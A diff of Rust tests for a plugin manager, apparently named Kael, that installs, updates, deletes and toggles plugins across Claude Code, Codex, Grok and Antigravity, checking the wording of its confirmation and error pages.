     assert!(goes(&[Provider::Grok], &[]).contains(" Grok also deletes the data that the plugin saved there."));
     assert!(goes(&[Provider::Grok, Provider::Claude], &[]).contains(" Claude Code and Grok also delete the settings and the data"));
     assert!(!goes(&[Provider::Codex, Provider::Antigravity], &[]).contains("the data"));
+    assert!(goes(&[Provider::Claude], &[]).contains(" clears the files away later.") && !goes(&[Provider::Codex], &[]).contains("later"));
     assert!(!goes(&[Provider::Codex], &[]).contains("hooks"));
     let with_a_hook = Held { files: Some(Files { parts: Parts { hooks: vec![hook("Stop", "say hi")], ..Parts::default() }, ..Files::default() }), ..held(Provider::Codex, State::On) };
     let hooked = plugin("demo", Place::Everywhere, vec![held(Provider::Claude, State::On), with_a_hook]);
@@ -1211,7 +1568,7 @@ fn the_page_that_deletes_names_what_stops_working() {
 
 /// A copy with one skill, under the id that an AI gives it.
 fn copy(provider: Provider, id: &str, skill: &str) -> Held {
-    let files = Files { folder: "/nowhere".into(), parts: Parts { skills: vec![skill.into()], ..Parts::default() }, ..Files::default() };
+    let files = Files { folder: "/nowhere/demo".into(), parts: Parts { skills: vec![skill.into()], ..Parts::default() }, ..Files::default() };
     Held { id: id.into(), from: id.contains('@').then(|| "shop".into()), files: Some(files), ..held(provider, State::On) }
 }
 
@@ -1219,14 +1576,109 @@ fn copy(provider: Provider, id: &str, skill: &str) -> Held {
 fn the_page_that_deletes_says_what_stays() {
     let of = |held: Vec<Held>, from: &[Provider]| deleting::what_goes(&Shelf::default(), &Listed { held, ..plugin("demo", Place::Everywhere, vec![]) }, from, &[]);
     let claudes = |state: State| vec![Held { state, ..copy(Provider::Claude, "demo@shop", "x") }, copy(Provider::Grok, "demo", "x")];
-    assert!(of(claudes(State::On), &[Provider::Grok]).contains(" Grok then uses Claude's, so it still has the plugin."));
+    assert!(of(claudes(State::On), &[Provider::Grok]).contains(" Grok then uses Claude Code's, so it still has the plugin."));
     assert!(!of(claudes(State::Off), &[Provider::Grok]).contains("Grok then uses"));
     let through_claude = Held { through_claude: true, ..copy(Provider::Grok, "demo@shop", "newer") };
     let mut three = vec![copy(Provider::Claude, "demo@shop", "x"), copy(Provider::Antigravity, "demo", "x"), through_claude];
     assert!(!of(three.clone(), &[Provider::Claude]).contains("another plugin"), "what Grok has of Claude's says nothing of Antigravity's");
     three[1] = copy(Provider::Antigravity, "demo", "y");
     assert!(of(three.clone(), &[Provider::Claude]).contains(" In antigravity it can be another plugin of the same name."));
-    assert!(!of(three, &[Provider::Claude, Provider::Antigravity]).contains("another plugin"), "it goes too");
+    assert!(!of(three.clone(), &[Provider::Claude, Provider::Antigravity]).contains("another plugin"), "it goes too");
+    let row = |held: Vec<Held>| Listed { held, ..plugin("demo", Place::Everywhere, vec![]) };
+    let ticked = |held: Vec<Held>| deleting::Deleting::of(&row(held), &[], None, vec![]).ticks.ticked();
+    assert_eq!(ticked(three.clone()), [Provider::Claude]);
+    let older = vec![copy(Provider::Claude, "demo@shop", "y"), copy(Provider::Codex, "demo@shop", "x"), copy(Provider::Antigravity, "demo", "y")];
+    assert_eq!(ticked(older), [Provider::Claude, Provider::Codex, Provider::Antigravity], "Codex has an older one, and Antigravity's is Claude Code's");
+    let typed = |from: &[Provider]| delete_text(&Shelf::default(), &row(three.clone()), from, 80, &Look::new(Style::off())).replace('\n', " ");
+    assert!(typed(&[Provider::Claude]).ends_with("Grok uses Claude Code's, so it goes there too.") && !typed(&[Provider::Antigravity]).contains("Grok"));
+    let everywhere = plugin("demo", Place::Everywhere, vec![held(Provider::Claude, State::On), held(Provider::Codex, State::On)]);
+    let in_a_project = |name: &str, from: &[Provider]| deleting::what_goes(&shelf(vec![everywhere.clone(), plugin(name, Place::Project, vec![held(Provider::Claude, State::On)])]), &everywhere, from, &[]).contains(" This project's own copy stays in Claude Code.");
+    assert!(in_a_project("demo", &[Provider::Claude]) && !in_a_project("demo", &[Provider::Codex]) && !in_a_project("other", &[Provider::Claude]));
+}
+
+#[test]
+fn the_page_that_deletes_names_a_yes_only_where_there_is_one_and_a_folder_that_stays() {
+    let of = |held: Vec<Held>| {
+        let from: Vec<Provider> = held.iter().map(|held| held.provider).collect();
+        deleting::what_goes(&Shelf::default(), &Listed { held, ..plugin("demo", Place::Everywhere, vec![]) }, &from, &[])
+    };
+    let in_folder = |folder: &str| {
+        let mut held = Held { is_from_here: true, ..copy(Provider::Claude, "demo@shop", "x") };
+        held.files.as_mut().unwrap().folder = folder.into();
+        held
+    };
+    let yes = || asks(1).held[0].waits.clone().unwrap().yes;
+    assert!(of(vec![copy(Provider::Claude, "demo@shop", "x")]).starts_with("Its files go. "));
+    assert!(of(vec![Held { given: yes(), ..copy(Provider::Claude, "demo@shop", "x") }]).starts_with("Its files go, and your yes to what it runs. "));
+    assert!(of(vec![in_folder("/mine/demo")]).starts_with("The plugin goes, but not its files: /mine/demo is a folder of yours, and stays. "));
+    assert!(of(vec![in_folder("/mine/demo"), copy(Provider::Codex, "demo@shop", "x")]).starts_with("Its files go. /mine/demo is a folder of yours, and stays. "));
+    assert!(of(vec![in_folder("/home/.claude/plugins/cache/shop/demo/1")]).starts_with("Its files go. "), "that is a copy");
+    let kaels = || Held { from: Some("kael".into()), ..in_folder("/kael/plugins/demo") };
+    assert!(of(vec![kaels()]).starts_with("Its files go. "), "Kael's own copy goes");
+    let from = |place: &str, held: Held| {
+        let shelf = Shelf { places: [("demo".to_string(), place.to_string())].into(), ..Shelf::default() };
+        deleting::what_goes(&shelf, &Listed { held: vec![held], ..plugin("demo", Place::Everywhere, vec![]) }, &[Provider::Claude], &[])
+    };
+    let mine = std::env::temp_dir().join("tool").display().to_string();
+    assert!(from(&mine, kaels()).starts_with(&format!("Its files go. {mine} is a folder of yours, and stays. ")), "{}", from(&mine, kaels()));
+    assert!(!from("o/r, tools", kaels()).contains("folder of yours") && !from(&mine, copy(Provider::Claude, "demo@shop", "x")).contains("folder of yours"));
+}
+
+#[test]
+fn a_page_of_files_that_changed_since_takes_no_yes() {
+    let shop = shop();
+    let (mut screen, asked) = page_to_add(&shop, "timer", &FROM_MARKETPLACES, &[]);
+    assert!(shown(&screen, 80, 28).contains("[y] add it"), "{}", shown(&screen, 80, 28));
+    let shelf = screen.shelf.clone();
+    screen.settle(Some(Said { shelf, line: Err(format!("claude: {}. Open it again.", plugin_add::CHANGED_SINCE)) }));
+    let text = shown(&screen, 80, 28);
+    assert!(text.contains("Open it again.") && !text.contains("[y]") && !text.contains("choose") && text.contains("[esc] back"), "{text}");
+    wait_for(&mut screen, PAUSE);
+    press(&mut screen, &[KeyCode::Char('y')]);
+    assert!(asked.lock().unwrap().is_empty());
+    press(&mut screen, &[KeyCode::Esc]);
+    answered(&mut screen);
+    press(&mut screen, &[KeyCode::Enter]);
+    answered(&mut screen);
+    assert!(shown(&screen, 80, 28).contains("[y] add it"), "it was read again: {}", shown(&screen, 80, 28));
+}
+
+#[test]
+fn the_plugins_that_one_needs_are_no_riddle() {
+    let shop = shop();
+    let page = |more: &str| {
+        shop.write("market/docs/.claude-plugin/plugin.json", &format!(r#"{{"name":"docs",{more}}}"#));
+        std::fs::remove_dir_all(shop.path().join("market/docs/hooks")).ok();
+        shown(&page_to_add(&shop, "docs", &FROM_MARKETPLACES, &[]).0, 200, 40)
+    };
+    let needy = page(r#""dependencies":["base"]"#);
+    assert!(needy.contains("which Claude Code would add") && needy.contains("It starts nothing by itself. ") && !needy.contains("Kael doesn't know"), "{needy}");
+    let odd = page(r#""dependencies":["base"],"launchers":["x"]"#);
+    assert!(odd.contains("it says something that Kael doesn't know"), "{odd}");
+}
+
+#[test]
+fn a_link_that_kael_cannot_take_says_which_it_takes() {
+    let shop = shop();
+    let (screen, _) = in_shop(&shop, vec![], true);
+    let mut screen = screen.adding(None, "");
+    answered(&mut screen);
+    screen.paste("https://github.com/a/b/pull/3");
+    let text = shown(&screen, 200, 28);
+    assert!(text.contains("It takes https links to a repository") && !text.contains("No plugin matches"), "{text}");
+}
+
+#[test]
+fn a_plugin_that_was_added_in_kael_says_where_it_came_from() {
+    let mine = Listed { held: vec![Held { from: Some("kael".into()), ..held(Provider::Claude, State::On) }], ..demo() };
+    let at = |places: &[(&str, &str)]| {
+        let places = places.iter().map(|(name, place)| (name.to_string(), place.to_string())).collect();
+        shown(&PluginScreen::open(Shelf { places, ..shelf(vec![mine.clone()]) }, "demo"), 80, 28)
+    };
+    assert!(at(&[("demo", "o/r, tools")]).contains("· from o/r, tools"), "{}", at(&[("demo", "o/r, tools")]));
+    assert!(at(&[]).contains("· from kael"), "one of before has no place");
+    let theirs = Shelf { places: [("demo".to_string(), "o/r".to_string())].into(), ..shelf(vec![demo()]) };
+    assert!(!shown(&PluginScreen::open(theirs, "demo"), 80, 28).contains("from o/r"));
 }
 
 #[test]
@@ -1239,7 +1691,7 @@ fn an_ai_that_has_it_under_another_name_is_not_said_to_go_without() {
     let shelf = on(vec![entry.clone(), inner("x")]);
     let page = shown(&open(shelf.clone()), 80, 28);
     assert!(page.contains("– antigravity  has it under the name inner") && !page.contains("[a] add to"), "{page}");
-    assert!(delete_text(&shelf, &entry, &[Provider::Claude], 200, &look).contains("In antigravity it is called inner, and stays there."));
+    assert!(delete_text(&shelf, &entry, &[Provider::Claude], 400, &look).contains("In antigravity it is called inner, and stays there."));
     let another = shown(&open(on(vec![entry.clone(), inner("y")])), 80, 28);
     assert!(another.contains("– antigravity  doesn't have it") && another.contains("[a] add to antigravity"), "{another}");
     let its_own = Listed { held: vec![copy(Provider::Claude, "inner@shop", "x"), copy(Provider::Antigravity, "inner", "x")], ..inner("x") };
@@ -1271,9 +1723,9 @@ fn what_grok_starts_is_shown_once_and_a_command_that_makes_headers_runs() {
     shop.write("market/timer/.claude-plugin/plugin.json", r#"{"name":"timer"}"#);
     shop.write("market/timer/.grok-plugin/plugin.json", r#"{"name":"timer","mcpServers":{"own":{"url":"https://x.example","headers_helper":"make-headers"}}}"#);
     let page = shown(&page_to_add(&shop, "timer", &[Provider::Claude, Provider::Grok], &[]).0, 90, 90);
-    assert!(page.contains("run the commands above") && page.matches("make-headers").count() == 1 && !page.contains("GROK, FROM CLAUDE'S"), "{page}");
+    assert!(page.contains("run the commands above") && page.matches("make-headers").count() == 1 && !page.contains("GROK, FROM CLAUDE CODE'S"), "{page}");
     let only_claude = shown(&page_to_add(&shop, "timer", &[Provider::Claude], &[]).0, 90, 90);
-    assert!(only_claude.contains("GROK, FROM CLAUDE'S"), "{only_claude}");
+    assert!(only_claude.contains("GROK, FROM CLAUDE CODE'S"), "{only_claude}");
 }
 
 #[test]
@@ -1283,4 +1735,92 @@ fn a_word_that_kael_does_not_know_runs_no_commands() {
     let (screen, _) = page_to_add(&shop, "timer", &[Provider::Claude], &[]);
     let page = shown(&screen, 90, 60);
     assert!(page.contains("mystery") && page.contains("It starts nothing by itself that Kael knows of") && !page.contains("run the commands"), "{page}");
+}
+
+#[test]
+fn an_update_ticks_no_other_plugin_and_shows_only_files_where_the_ai_can_not_have_it() {
+    let shop = kael_testkit::temp_folder::Dir::new();
+    shop.write("docs/.claude-plugin/plugin.json", r#"{"name":"docs","version":"2"}"#);
+    shop.write("docs/skills/new/SKILL.md", "New");
+    let place = shop.path().join("docs").display().to_string();
+    let Ok(Found::Plugin(mut newest)) = plugin_add::look_in(&place, None, std::path::Path::new("/"), &[], &plugin_add::Stop::default()) else { panic!("it is a plugin") };
+    for (provider, of) in &mut newest.of {
+        if *provider == Provider::Codex {
+            *of = Err("it needs another one".into());
+        }
+    }
+    let one = |provider, can_be_another| plugin_add::Update { was: Held { version: "1".into(), ..held(provider, State::On) }, files: Some(vec!["a.sh".into()]), why_not: None, can_be_another };
+    let update = ToUpdate { plugin: *newest, of: vec![one(Provider::Claude, false), one(Provider::Codex, false), one(Provider::Antigravity, true)], notes: vec![] };
+    assert_eq!(updating::first_ticked(&update, &[]), [Provider::Claude, Provider::Codex]);
+    assert_eq!(updating::first_ticked(&update, &[Provider::Antigravity]), [Provider::Antigravity], "the person names it");
+    let refused = ToUpdate { of: vec![plugin_add::Update { why_not: Some("it is off there".into()), files: None, ..one(Provider::Claude, false) }], ..update.clone() };
+    assert!(updating::first_ticked(&refused, &[Provider::Claude]).is_empty());
+    assert!(updating::text(&refused, 80, &Look::new(Style::off())).join("\n").contains("Kael can't tell which files change"));
+    let speaks_of = |of: Vec<plugin_add::Update>| updating::text(&ToUpdate { of, ..update.clone() }, 80, &Look::new(Style::off())).join("\n").contains("Antigravity");
+    assert!(speaks_of(vec![one(Provider::Antigravity, false)]) && !speaks_of(vec![one(Provider::Claude, false)]), "only where it has the plugin");
+    let newest = ToUpdate { of: vec![], notes: vec!["Only claude knows.".into()], ..update.clone() };
+    assert_eq!(updating::is_new("demo", &newest), "Every AI that has demo has its newest version. Only claude knows.");
+    let text = updating::text(&update, 80, &Look::new(Style::off())).join("\n");
+    let codexs = text.split("WHAT CHANGES").skip(1).find(|part| part.lines().next().unwrap().contains("CODEX")).unwrap_or_else(|| panic!("{text}"));
+    assert!(text.contains("version 1 → 2") && text.contains("+ skill new"), "{text}");
+    assert!(text.replace('\n', " ").contains("In antigravity it can be another plugin of the same name"), "{text}");
+    assert!(codexs.contains("1 file changed: a.sh") && !codexs.split("\n\n").next().unwrap().contains(['−', '+', '→']), "{text}");
+}
+
+#[test]
+fn a_page_names_the_settings_that_could_not_be_read() {
+    let shop = shop();
+    let note = "/c/config.toml is not valid TOML, so Kael can't tell all of what is installed and on";
+    let open = || {
+        let shelf = Shelf { notes: vec![note.into()], ..shelf(vec![demo()]) };
+        PluginScreen::open(shelf, "demo").with(Box::new(Shop { root: shop.path().into(), asked: Asked::default(), works: true, is_closed: false }))
+    };
+    let mut updating = open().updating();
+    answered(&mut updating);
+    for screen in [open().deleting(), open().switching(false), updating] {
+        let page = shown(&screen, 100, 40);
+        assert!(page.contains(note), "{page}");
+    }
+}
+
+#[test]
+fn a_page_that_can_not_open_says_why() {
+    let shop = shop();
+    let of_the_project = || Listed { place: Place::Project, ..demo() };
+    let open = |plugins: Vec<Listed>, words: &str| PluginScreen::open(shelf(plugins), words).with(Box::new(Shop { root: shop.path().into(), asked: Asked::default(), works: true, is_closed: false }));
+    for (screen, why) in [
+        (open(vec![of_the_project()], "demo").updating(), "✗ this project brings it, so it changes with the project"),
+        (open(vec![of_the_project()], "demo").switching(true), "✗ claude: this project brings it"),
+        (open(vec![demo()], "nope").updating(), "✗ there is no plugin called nope"),
+        (open(vec![demo()], "nope").switching(true), "✗ there is no plugin called nope"),
+        (open(vec![demo()], "nope").deleting(), "✗ there is no plugin called nope"),
+        (open(vec![demo(), Listed { held: vec![copy(Provider::Codex, "demo@other", "x")], ..demo() }], "demo").deleting(), "✗ you have more than one plugin called demo"),
+        (open(vec![demo()], "").switching(false), "✗ no plugin is named. Open the one that you mean"),
+        (open(vec![demo()], "demo").only(vec![Provider::Antigravity]).deleting(), "✗ antigravity doesn't have demo"),
+        (open(vec![demo()], "demo").only(vec![Provider::Antigravity]).switching(false), "✗ antigravity doesn't have demo"),
+        (open(vec![demo()], "demo").only(vec![Provider::Grok]).updating(), "✗ grok: it uses Claude Code's, so it goes with that one"),
+    ] {
+        let page = shown(&screen, 90, 28);
+        assert!(page.contains(why), "{why}: {page}");
+    }
+}
+
+#[test]
+fn what_was_typed_is_chosen_already_on_the_page_that_turns_a_plugin_on_or_off() {
+    let of = |held: Vec<Held>, only: Vec<Provider>, on| PluginScreen::open(shelf(vec![Listed { held, ..demo() }]), "demo").with(Box::new(Host(None))).only(only).switching(on);
+    let both = || vec![held(Provider::Claude, State::On), held(Provider::Codex, State::On)];
+    let text = shown(&of(both(), vec![Provider::Codex], false), 80, 28);
+    assert!(text.contains("✓ claude") && text.contains("○ codex") && text.contains("[y] turn it off in codex"), "{text}");
+    assert!(shown(&of(both(), vec![], false), 80, 28).contains("[y] turn it off in claude and codex"));
+    let text = shown(&of(both(), vec![], true), 80, 28);
+    assert!(!text.contains("[y]") && text.contains("✓ demo is on already in claude and codex."), "{text}");
+    let off = || vec![held(Provider::Claude, State::Off), held(Provider::Codex, State::On)];
+    assert!(shown(&of(off(), vec![Provider::Claude], false), 80, 28).contains("✓ demo is off already in claude."));
+    assert!(!shown(&of(off(), vec![], false), 80, 28).contains("already"));
+    let groks = |only| shown(&of(vec![held(Provider::Claude, State::On), Held { id: "demo".into(), ..held(Provider::Grok, State::On) }], only, false), 80, 28).contains("the comments in it go");
+    assert!(groks(vec![]) && !groks(vec![Provider::Claude]), "only where Grok has a copy of its own that changes");
+    let through = Held { through_claude: true, ..held(Provider::Grok, State::On) };
+    let text = shown(&of(vec![held(Provider::Claude, State::On), through], vec![], false), 80, 28);
+    assert!(text.contains("✓ grok") && text.contains("grok: on, and it uses Claude Code's"), "{text}");
+    assert!(text.contains("[y] turn it off in claude") && !text.contains("[y] turn it off in claude and"), "{text}");
 }
